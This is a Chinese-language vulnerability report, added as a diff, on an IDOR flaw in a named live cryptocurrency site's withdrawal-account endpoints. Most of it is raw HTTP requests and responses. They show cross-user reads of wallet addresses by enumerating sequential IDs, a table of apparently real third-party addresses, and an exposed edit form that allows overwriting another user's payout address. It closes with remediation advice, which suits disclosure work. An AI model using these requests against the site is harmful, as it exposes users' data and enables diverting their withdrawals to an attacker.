@@ -1,0 +1,94 @@
+## GCRIG 提现账户 IDOR（/account/user/withdraw/details/{id}）
+
+### 一、前置条件
+- 目标：https://gcrig.com（Laravel，server: LiteSpeed）
+- 一个已注册并邮箱验证的**普通用户**账号（无需特权）；该站注册/登录的 reCAPTCHA 仅 required 校验
+- 登录后获得两个 Cookie：`gcrig_session=<SESSION>`、`XSRF-TOKEN=<TOKEN>`
+- 测试账号（脱敏）：`<TEST_ACCOUNT_EMAIL>` / `<REDACTED>`，自有提现账户 id=144，余额 $5.00
+
+### 二、原始请求与回显（2026-11-03 19:30–19:50 UTC 实测）
+
+#### 1) 会话有效性基线
+```
+GET /account/user/dashboard HTTP/2
+Host: gcrig.com
+Cookie: gcrig_session=<SESSION>; XSRF-TOKEN=<TOKEN>
+```
+```
+HTTP/2 200, 63444B, title "GCRIG - Dashboard", 余额 $5.00
+```
+
+#### 2) 跨用户读取他人提现账户 143（核心 PoC）
+```
+GET /account/user/withdraw/details/143 HTTP/2
+Host: gcrig.com
+Cookie: gcrig_session=<SESSION>; XSRF-TOKEN=<TOKEN>
+```
+```
+HTTP/2 200
+content-type: application/json
+704B
+
+{"html":"...Withdraw Account ... USDT( trc20)-USD ... Recipient wallet address ... TQn9Y2khEsLJW1ChVWFMSMeRDow5KcbLSE..."}
+```
+→ 该地址不属于会话 A 的任何账户（A 自有 id=144 的地址为 bc1q…），判定为**跨用户越权读取**。
+
+#### 3) 主键遍历对照（id 为连续自增整数）
+| id | 状态 | 体积 | 返回的收款钱包地址（观察值，已按需截断） |
+|----|------|------|------------------------------------------|
+| 5   | 200  | 690B | `0x7A5326766F9876D519648eD0885E4A3586a837Ab` |
+| 10  | 200  | 714B | `0x1b5b80c6b5da84195dc17717327d8c06909a1b60` |
+| 50  | 200  | 704B | `TBj312rEbSaXLBkdPtp899DRrXVQFyAaby` |
+| 100 | 200  | 704B | `TX5Kf6WBiNpR7AhN86qriCEB91yMY8AHY9` |
+| 143 | 200  | 704B | `TQn9Y2khEsLJW1ChVWFMSMeRDow5KcbLSE` |
+| 144（自有） | 200 | 699B | `bc1qtestA6274walletaddressxxxxxxxxxxxxxxxx` |
+
+四个他人 id 返回四个互不相同的真实地址，且与自有账户 144 不同 → `{accountId}` 直接用来选记录，主键连续（自建账户即 144），可全量遍历。
+
+#### 4) 鉴权口径：只校验登录，不校验归属
+```
+GET /account/user/withdraw/details/143 HTTP/2
+Host: gcrig.com
+（不带任何 Cookie）
+```
+```
+HTTP/2 302
+Location: https://gcrig.com/account/login
+```
+
+#### 5) 写面：拿到他人账户的预填编辑表单（含 PUT 覆盖语义）
+```
+GET /account/user/withdraw/account/143/edit HTTP/2
+Host: gcrig.com
+Cookie: gcrig_session=<SESSION>; XSRF-TOKEN=<TOKEN>
+```
+```
+HTTP/2 200
+content-type: text/html
+55069B
+
+<form action="https://gcrig.com/account/user/withdraw/account/143" method="POST">
+  <input name="_method" value="PUT">
+  <input name="credentials[Recipient wallet address][value]"
+         value="TQn9Y2khEsLJW1ChVWFMSMeRDow5KcbLSE">
+```
+表单把**他人**的收款地址预填进可提交的表单 → 存在越权改写他人提现收款地址的写面（一旦提交，受害者提现资金落到攻击者钱包）。本轮**未提交 PUT**，以免破坏真实数据；验证写面请在两个自建测试账号间互相改并立即还原。
+
+### 三、判据（三条缺一不可）
+1. 不同 id 返回**不同用户各自的**收款地址，且不等于自己的 → 主键直接选记录（排除"参数被忽略/总是返回自己"）。
+2. 无 Cookie 时 302 到登录页 → 只做登录校验（证明不是公开接口）。
+3. 用**两个自己的账号**交叉读（B 读 A 的 id）也能读到 → 彻底排除归属校验假象。
+
+### 四、信道可信度对照
+- `GET /account/README.md` → 200 / 4047B（正常内容）
+- `GET /account/zz9_nope` → 404 / 5061B（正常 404 页）
+- 二者说明 200/704B 这类响应是真实业务数据，而非 WAF 或 SPA fallback 的伪 200。
+
+### 五、影响
+- 批量获取全站用户提现收款地址（USDT/TRC20/ERC20/BTC），可用于资金流画像、社工欺诈、"换地址"投毒；
+- 配合写面可越权把受害者提现收款地址改成攻击者地址 → 后续提现资金劫持（高危）。
+
+### 六、修复建议（给防守方）
+- 在 `details`/`edit`/`update` 三个动作里用 `where('user_id', auth()->id())` 约束，并改为路由模型绑定 + Policy 授权；
+- accountId 换成不可枚举的 UUID/哈希 id；
+- 写操作服务端二次校验归属 + 敏感变更走邮箱/2FA 确认 + 变更通知。
